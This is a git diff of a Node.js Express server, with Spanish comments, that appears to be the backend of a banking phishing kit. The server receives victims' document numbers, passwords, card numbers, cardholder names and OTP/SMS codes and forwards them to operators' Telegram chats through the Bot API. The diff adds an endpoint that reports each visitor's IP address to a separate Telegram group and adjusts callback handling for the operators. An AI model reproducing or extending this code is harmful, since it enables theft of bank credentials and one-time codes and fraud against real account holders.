@@ -7,7 +7,8 @@ app.use(cors());
 app.use(express.json());
 
 const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
-const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;                 // Grupo sucursal / OTP / tarjeta
+const TELEGRAM_CHAT_ID_VISITAS = process.env.TELEGRAM_CHAT_ID_VISITAS; // Grupo avisos de ingreso al index
 const PUBLIC_URL = (process.env.PUBLIC_URL || process.env.RENDER_EXTERNAL_URL || '').replace(/\/$/, '');
 
 const solicitudes = new Map();
@@ -30,6 +31,35 @@ async function registrarWebhook() {
     }
 }
 
+// 1. Aviso de nuevo ingreso al index (va al chat de visitas)
+app.post('/api/visita', async (req, res) => {
+    try {
+        if (!TELEGRAM_CHAT_ID_VISITAS) {
+            console.warn('⚠️ TELEGRAM_CHAT_ID_VISITAS no definido');
+            return res.json({ ok: false });
+        }
+
+        const ip = (req.headers['x-forwarded-for'] || req.socket.remoteAddress || '').split(',')[0].trim();
+        const texto = `🔔 *Nuevo ingreso*\n🌐 *IP:* \`${ip}\``;
+
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID_VISITAS,
+                text: texto,
+                parse_mode: 'Markdown'
+            })
+        });
+
+        res.json({ ok: true });
+    } catch (err) {
+        console.error('Error en /api/visita:', err);
+        res.status(500).json({ ok: false });
+    }
+});
+
+// 2. Solicitudes de sucursal, OTP, SMS y tarjeta (van al chat de sucursal)
 app.post('/api/solicitud', async (req, res) => {
     try {
         const { tipo, documento, clave, ultimos4, titular, numeroTarjeta, padreId } = req.body;
@@ -150,7 +180,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
+                chat_id: callback.message.chat.id,
                 message_id: callback.message.message_id,
                 reply_markup: { inline_keyboard: [] }
             })
